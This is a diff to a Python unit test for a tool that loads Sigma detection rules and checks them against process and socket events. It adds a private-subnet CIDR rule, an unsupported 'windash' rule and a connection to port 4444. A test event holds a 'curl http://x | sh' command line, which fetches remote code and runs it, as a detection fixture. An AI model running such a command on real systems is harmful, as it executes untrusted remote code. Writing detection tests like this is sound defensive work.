@@ -46,22 +46,34 @@ class TestSigmaYamlAndAttackStix(unittest.TestCase):
                 "  condition: selection | count() > 5\n",
                 encoding="utf-8",
             )
-            (td / "bad_cidr.yml").write_text(
-                "title: CIDR rule\n"
-                "id: comm-bad-2\n"
+            (td / "ok_cidr.yml").write_text(
+                "title: Private subnet outbound\n"
+                "id: comm-cidr-1\n"
+                "level: medium\n"
                 "detection:\n"
                 "  selection:\n"
                 "    DestinationIp|cidr: '10.0.0.0/8'\n"
                 "  condition: selection\n",
                 encoding="utf-8",
             )
+            (td / "bad_windash.yml").write_text(
+                "title: Windash rule\n"
+                "id: comm-bad-2\n"
+                "detection:\n"
+                "  selection:\n"
+                "    CommandLine|windash: '-exec'\n"
+                "  condition: selection\n",
+                encoding="utf-8",
+            )
 
-            events = [{"exe_path": "/bin/sh", "cmdline": "sh -c 'curl http://x | sh'", "_artifact_path": "volatile/processes.jsonl"}]
+            events = [
+                {"exe_path": "/bin/sh", "cmdline": "sh -c 'curl http://x | sh'", "_artifact_path": "volatile/processes.jsonl"},
+                {"remote_addr": "10.20.30.40", "remote_port": 4444, "_artifact_path": "volatile/sockets.jsonl"},
+            ]
             res = evaluate_community_rules(events, td)
-            self.assertEqual(res["supported_loaded"], 1)
+            self.assertEqual(res["supported_loaded"], 2)
             self.assertEqual(res["unsupported_count"], 2)
-            self.assertEqual(len(res["findings"]), 1)
-            self.assertEqual(res["findings"][0]["id"], "comm-001")
+            self.assertEqual({f["id"] for f in res["findings"]}, {"comm-001", "comm-cidr-1"})
 
     def test_load_attack_stix_bundle(self) -> None:
         with tempfile.TemporaryDirectory() as tmpdir:
